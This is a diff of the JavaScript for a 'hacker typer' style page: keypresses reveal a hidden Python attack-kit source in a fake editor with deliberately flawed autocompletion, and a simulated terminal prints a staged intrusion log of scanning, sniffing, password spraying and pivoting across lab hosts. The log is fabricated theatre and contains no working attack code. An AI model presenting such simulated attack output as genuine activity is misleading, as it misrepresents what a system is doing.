+const PY_KEYWORDS = [
+  "async", "await", "break", "class", "continue", "def", "elif", "else",
+  "except", "finally", "for", "from", "global", "import", "lambda", "None",
+  "not", "pass", "raise", "return", "True", "False", "try", "while", "with", "yield",
+];
+
+const WRONG_AFTER_DEF = ["main", "run", "handle_request", "init", "process", "execute", "callback"];
+const WRONG_AFTER_IMPORT = ["os", "sys", "json", "asyncio", "typing", "pathlib", "socket"];
+const WRONG_AFTER_DOT = ["get", "items", "keys", "encode", "decode", "strip", "split", "format", "read", "write"];
+const WRONG_AFTER_EQ = ["None", "True", "False", "[]", "{}", '""', "0", "self"];
+const WRONG_AFTER_PAREN = ["self", "ctx", "host", "path", "True", "None", '""'];
+const WRONG_MID = {
+  ret: ["retry", "retrieve", "retval"],
+  retu: ["retry", "retval"],
+  retur: ["retries"],
+  imp: ["implies", "impl"],
+  impo: ["impose"],
+  impor: ["important"],
+  asy: ["asyncore", "asynchio"],
+  asyn: ["asynchio"],
+  awa: ["awake", "award"],
+  awai: ["awaitable"],
+  cla: ["clause", "clamp"],
+  clas: ["classic"],
+  log: ["logout", "logic"],
+  logg: ["loggy"],
+  awaite: ["awaited"],
+  defa: ["defaulted"],
+  fro: ["frozen", "front"],
+  yi: ["yin", "yielded"],
+};
+
+function ensureSource() {
+  if (sourceIndex >= SOURCE.length) {
+    sourceIndex = SOURCE.indexOf("def syn_sweep");
+    if (sourceIndex < 0) sourceIndex = SOURCE.indexOf("class ShadowNet");
+    if (sourceIndex < 0) sourceIndex = 0;
+    shown += "\n\n# --- shadow-net re-armed ---\n\n";
+  }
+}
+
+/** Upcoming identifier / short token from SOURCE */
+function peekToken() {
+  ensureSource();
+  const rest = SOURCE.slice(sourceIndex);
+  const m = rest.match(/^[A-Za-z_][A-Za-z0-9_]*/);
+  return m ? m[0] : "";
+}
+
+function typedIdentSuffix() {
+  const m = shown.match(/[A-Za-z_][A-Za-z0-9_]*$/);
+  return m ? m[0] : "";
+}
+
+/** Stable 0..1 from sourceIndex + salt (ghost must not flicker while pinned) */
+function ghostUnit(salt) {
+  let x = (sourceIndex * 2654435761) ^ (salt * 9749);
+  x = Math.imul(x ^ (x >>> 16), 2246822507);
+  x = Math.imul(x ^ (x >>> 13), 3266489909);
+  x ^= x >>> 16;
+  return (x >>> 0) / 4294967296;
+}
+
+function pickWrong(list, salt) {
+  if (!list || !list.length) return "";
+  return list[Math.floor(ghostUnit(salt) * list.length) % list.length];
+}
+
+/**
+ * Only offer ghost when the next bit is plausibly predictable.
+ * Often returns null (no ghost). Sometimes a wrong-but-plausible suggestion.
+ */
+function decideGhost() {
+  ensureSource();
+  const rest = SOURCE.slice(sourceIndex);
+  if (!rest) return { text: "", wrong: false };
+
+  const remIdent = (rest.match(/^[A-Za-z_][A-Za-z0-9_]*/)?.[0]) || "";
+  const typed = typedIdentSuffix();
+  const lineRest = rest.split("\n")[0];
+
+  let eligible = null; // { text, kind }
+
+  // Mid-token: finishing a keyword / identifier already started
+  if (typed.length >= 2 && remIdent.length >= 1) {
+    const full = typed + remIdent;
+    const isKw = PY_KEYWORDS.some((k) => k.startsWith(typed) && k.length > typed.length);
+    const looksIdent = full.length >= 4 && remIdent.length <= 24;
+    if (isKw || looksIdent) {
+      eligible = { text: remIdent, kind: "midtoken", typed };
+    }
+  }
+
+  // After common triggers (caret not mid-ident)
+  if (!eligible && !typed) {
+    if (/(?:^|[\s;])(?:async\s+)?def\s+$/.test(shown) && remIdent) {
+      eligible = { text: remIdent, kind: "after_def" };
+    } else if (/(?:^|[\s;])(?:import|from)\s+$/.test(shown) && remIdent) {
+      eligible = { text: remIdent, kind: "after_import" };
+    } else if (/(?:^|[\s;])(?:class|return|await|raise|with)\s+$/.test(shown) && lineRest) {
+      const bit = remIdent || lineRest.slice(0, Math.min(16, lineRest.length));
+      if (bit) eligible = { text: bit, kind: "after_kw" };
+    } else if (/\.\s*$/.test(shown) && remIdent) {
+      eligible = { text: remIdent, kind: "after_dot" };
+    } else if (/\(\s*$/.test(shown) && /^[A-Za-z_"']/.test(rest)) {
+      const bit = remIdent || (rest.match(/^["'][^"']{0,12}/)?.[0]) || "";
+      if (bit) eligible = { text: bit, kind: "after_paren" };
+    } else if (/[=]\s*$/.test(shown) && /^[A-Za-z_"'(\[]/.test(rest)) {
+      const bit = remIdent || (rest.match(/^["'][^"']{0,10}["']?/)?.[0]) || (rest.match(/^[\[{]/)?.[0]) || "";
+      if (bit) eligible = { text: bit, kind: "after_eq" };
+    }
+  }
+
+  if (!eligible || !eligible.text) {
+    return { text: "", wrong: false };
+  }
+
+  // Often no ghost even when eligible (~55% suppress)
+  if (ghostUnit(11) < 0.55) {
+    return { text: "", wrong: false };
+  }
+
+  // Sometimes wrong-but-plausible (~22% of shown ghosts)
+  if (ghostUnit(29) < 0.22) {
+    let wrong = "";
+    if (eligible.kind === "midtoken" && eligible.typed) {
+      const alts = WRONG_MID[eligible.typed.toLowerCase()];
+      wrong = pickWrong(alts, 41);
+      // If no mapped alt, mutate: swap ending
+      if (!wrong && eligible.text.length >= 2) {
+        const pool = ["Value", "Config", "Helper", "State", "Error", "Info"];
+        wrong = eligible.text.slice(0, Math.max(1, eligible.text.length - 2)) + pickWrong(pool, 43);
+      }
+    } else if (eligible.kind === "after_def") {
+      wrong = pickWrong(WRONG_AFTER_DEF, 47);
+    } else if (eligible.kind === "after_import") {
+      wrong = pickWrong(WRONG_AFTER_IMPORT, 53);
+    } else if (eligible.kind === "after_dot") {
+      wrong = pickWrong(WRONG_AFTER_DOT, 59);
+    } else if (eligible.kind === "after_eq") {
+      wrong = pickWrong(WRONG_AFTER_EQ, 61);
+    } else if (eligible.kind === "after_paren") {
+      wrong = pickWrong(WRONG_AFTER_PAREN, 67);
+    } else {
+      wrong = pickWrong(["data", "result", "value", "cfg", "opts"], 71);
+    }
+    // Don't "wrong" into the correct text
+    if (wrong && wrong !== eligible.text) {
+      return { text: wrong, wrong: true };
+    }
+  }
+
+  return { text: eligible.text, wrong: false };
+}
+
+/** Sticky ghost for current sourceIndex — no flicker on re-render */
+function computeGhost() {
+  ensureSource();
+  if (ghostPinnedAt === sourceIndex) {
+    return ghostText;
+  }
+  const decided = decideGhost();
+  ghostPinnedAt = sourceIndex;
+  ghostText = decided.text;
+  ghostWrong = decided.wrong;
+  return ghostText;
+}
+
+function bar(pct) {
+  const w = 24;
+  const filled = Math.max(0, Math.min(w, Math.round((pct / 100) * w)));
+  const empty = w - filled;
+  return `<span class="term-bar">[<span class="term-bar-fill">${"█".repeat(filled)}</span>${"░".repeat(empty)}] ${String(pct).padStart(3, " ")}%</span>`;
+}
+
+function ts() {
+  const d = new Date();
+  const p = (n) => String(n).padStart(2, "0");
+  return `${d.getFullYear()}-${p(d.getMonth() + 1)}-${p(d.getDate())} ${p(d.getHours())}:${p(d.getMinutes())}:${p(d.getSeconds())}`;
+}
+
+function renderEditor() {
+  ghostText = computeGhost();
+  const highlighted = highlightPython(shown);
+  const lines = highlighted.split("\n");
+  const ghostHtml = ghostText
+    ? `<span class="ghost">${escapeHtml(ghostText)}</span>`
+    : "";
+
+  const htmlLines = lines.map((ln, i) => {
+    const isLast = i === lines.length - 1;
+    if (isLast) {
+      return `<div class="code-line current">${ln || ""}<span class="cursor"></span>${ghostHtml}</div>`;
+    }
+    return `<div class="code-line">${ln || " "}</div>`;
+  });
+  editorEl.innerHTML = htmlLines.join("");
+  gutterEl.innerHTML = lines.map((_, i) => `<div class="ln">${i + 1}</div>`).join("");
+
+  const plainLines = shown.split("\n");
+  const line = plainLines.length;
+  const col = (plainLines[plainLines.length - 1] || "").length + 1;
+  statusPos.textContent = `Ln ${line}, Col ${col}`;
+
+  editorEl.scrollTop = editorEl.scrollHeight;
+  gutterEl.scrollTop = editorEl.scrollTop;
+}
+
+function renderTerminal() {
+  const cursor = runStarted ? "" : '<span class="term-cursor"></span>';
+  terminalEl.innerHTML = termLog + liveLine + cursor;
+  terminalEl.scrollTop = terminalEl.scrollHeight;
+}
+
+function stopLive() {
+  if (liveTimer) {
+    clearInterval(liveTimer);
+    liveTimer = null;
+  }
+}
+
+function buildLiveLine() {
+  const spin = SPIN[spinFrame % SPIN.length];
+  const status = LIVE_STATUS[statusIdx % LIVE_STATUS.length];
+  return `<span class="term-live"><span class="term-spin">${spin}</span> ${status}  ${bar(progressPct)}  <span class="term-dim">pid=48291 workers=128</span></span>`;
+}
+
+function appendLog(htmlLine) {
+  termLog += htmlLine + "\n";
+}
+
+function kickoffTerminalRun() {
+  runStarted = true;
+  progressPct = 3;
+  statusIdx = 0;
+  spinFrame = 0;
+  tickCount = 0;
+  lineIndex = 0;
+
+  termLog = PROMPT + `<span class="term-cmd">python3 src/exploit_chain.py max --live</span>\n`;
+  appendLog(`<span class="term-dim">${ts()}</span> <span class="term-info">[INFO]</span> ShadowNet boot · attrappe mode`);
+  appendLog(`<span class="term-spin">⠋</span> loading scanner / sniffer / ssh_break / shells / crypto_ops`);
+  appendLog(`<span class="term-dim">${ts()}</span> <span class="term-info">[INFO]</span> === SHADOW-NET START run_id=a8f3c91e2b01 operator=max ===`);
+  appendLog(`<span class="term-ok">[OK]</span> scope loaded · 4 hosts painted on the board`);
+  appendLog(`<span class="term-dim">  ├─</span> gateway.lab     <span class="term-dim">10.0.0.1</span>   <span class="term-spin">⠋</span> SYN…`);
+  appendLog(`<span class="term-dim">  ├─</span> dc01.corp.local <span class="term-dim">10.0.0.10</span>  <span class="term-spin">⠙</span> sniffing`);
+  appendLog(`<span class="term-dim">  ├─</span> filesrv01       <span class="term-dim">10.0.0.42</span>  <span class="term-spin">⠹</span> spraying`);
+  appendLog(`<span class="term-dim">  └─</span> jumpbox         <span class="term-dim">10.0.0.77</span>  <span class="term-spin">⠸</span> pivoting`);
+  appendLog(`<span class="term-info">[NET]</span> ${CONN_FLICKER[0]}`);
+  appendLog(`<span class="term-info">[NET]</span> ${CONN_FLICKER[1]}`);
+  appendLog(`<span class="term-dim">${ts()}</span> <span class="term-info">[INFO]</span> PacketTap up · workers=256 · bpf=tcp or udp`);
+  liveLine = buildLiveLine();
+  renderTerminal();
+
+  stopLive();
+  liveTimer = setInterval(() => {
+    tickCount++;
+    spinFrame++;
+    if (progressPct < 97 && tickCount % 2 === 0) {
+      progressPct = Math.min(97, progressPct + 1 + (tickCount % 3 === 0 ? 1 : 0));
+    }
+    if (tickCount % 14 === 0) statusIdx++;
+    if (tickCount % 18 === 0) {
+      const conn = CONN_FLICKER[tickCount % CONN_FLICKER.length];
+      appendLog(`<span class="term-info">[NET]</span> ${conn}  <span class="term-dim">rtt=${12 + (tickCount % 40)}ms</span>`);
+    }
+    if (tickCount % 22 === 0) {
+      appendLog(`<span class="term-dim">${ts()}</span> <span class="term-spin">${SPIN[spinFrame % SPIN.length]}</span> probe batch #${Math.floor(tickCount / 22)} · sockets open=${40 + (tickCount % 80)}`);
+    }
+    if (tickCount % 12 === 0) {
+      if (lineIndex >= TERMINAL_LINES.length) {
+        lineIndex = 0;
+        appendLog(`<span class="term-dim"># re-arming chain…</span>`);
+        progressPct = Math.max(12, progressPct - 30);
+      }
+      appendLog(`<span class="term-dim">${ts()}</span> ${TERMINAL_LINES[lineIndex]}`);
+      lineIndex++;
+      progressPct = Math.min(99, progressPct + 2);
+    }
+    liveLine = buildLiveLine();
+    renderTerminal();
+  }, 90);
+}
+
+function typeChars(n) {
+  ensureSource();
+  const slice = SOURCE.slice(sourceIndex, sourceIndex + n);
+  shown += slice;
+  sourceIndex += slice.length;
+  renderEditor();
+}
+
+/** Mostly 1 char/key, occasionally 2; token completes only via Tab/ghost */
+function charsForKey(e) {
+  ensureSource();
+  computeGhost();
+
+  if (e.key === "Tab") {
+    if (!ghostText) return 0; // nothing to accept
+    if (ghostWrong) return -1; // special: insert wrong text path
+    // Correct ghost is a prefix of upcoming SOURCE
+    return ghostText.length;
+  }
+
+  // Mostly single character; ~18% of the time two characters
+  return Math.random() < 0.18 ? 2 : 1;
+}
+
+function acceptWrongGhost() {
+  shown += ghostText;
+  // Skip the real remaining identifier so we don't immediately overwrite the miss
+  const rem = peekToken();
+  if (rem) sourceIndex += rem.length;
+  ghostText = "";
+  ghostWrong = false;
+  ghostPinnedAt = -1;
+  renderEditor();
+}
+
+function onKey(e) {
+  if (e.metaKey || e.ctrlKey || e.altKey) {
+    if (e.key === "l" && (e.metaKey || e.ctrlKey)) {
+      e.preventDefault();
+      resetAll();
+    }
+    return;
+  }
+  if (e.key === "Escape") {
+    e.preventDefault();
+    resetAll();
+    return;
+  }
+  if (e.key.length === 1 || e.key === "Enter" || e.key === "Tab" || e.key === "Backspace") {
+    e.preventDefault();
+  }
+
+  if (e.key === "Backspace") {
+    if (shown.length > 0) {
+      const cut = Math.min(Math.random() < 0.2 ? 2 : 1, shown.length);
+      shown = shown.slice(0, -cut);
+      sourceIndex = Math.max(0, sourceIndex - cut);
+      ghostPinnedAt = -1;
+      renderEditor();
+    }
+    return;
+  }
+
+  computeGhost();
+  const n = charsForKey(e);
+  if (n === -1) {
+    acceptWrongGhost();
+  } else if (n > 0) {
+    typeChars(n);
+  }
+
+  // First keypress starts terminal; further keys only fill the editor
+  if (!runStarted) {
+    kickoffTerminalRun();
+  }
+  keyCount++;
+
+  if (hintEl && !hintEl.classList.contains("fade")) {
+    hintEl.classList.add("fade");
+  }
+}
+
+function resetAll() {
+  stopLive();
+  sourceIndex = 0;
+  shown = "";
+  termLog = "";
+  liveLine = "";
+  keyCount = 0;
+  runStarted = false;
+  lineIndex = 0;
+  spinFrame = 0;
+  progressPct = 0;
+  statusIdx = 0;
+  tickCount = 0;
+  ghostText = "";
+  ghostWrong = false;
+  ghostPinnedAt = -1;
+  seedOpenFile();
+  if (hintEl) hintEl.classList.remove("fade");
+}
+
+function seedOpenFile() {
+  // Open with shebang + imports already visible; typing continues into the kit
+  let seedUntil = SOURCE.indexOf("C2_HOST");
+  if (seedUntil < 0) seedUntil = SOURCE.indexOf("class ShadowNet");
+  sourceIndex = 0;
+  shown = "";
+  typeChars(seedUntil > 0 ? seedUntil : 400);
+  termLog = PROMPT;
+  liveLine = "";
+  renderTerminal();
+}
+
+document.addEventListener("keydown", onKey);
+editorEl.addEventListener("click", () => editorEl.focus());
+document.body.addEventListener("click", () => editorEl.focus());
+
+seedOpenFile();
+editorEl.focus();
+
+setTimeout(() => {
+  if (hintEl) hintEl.classList.add("fade");
+}, 5000);
+
+</script>
+</body>
+</html>
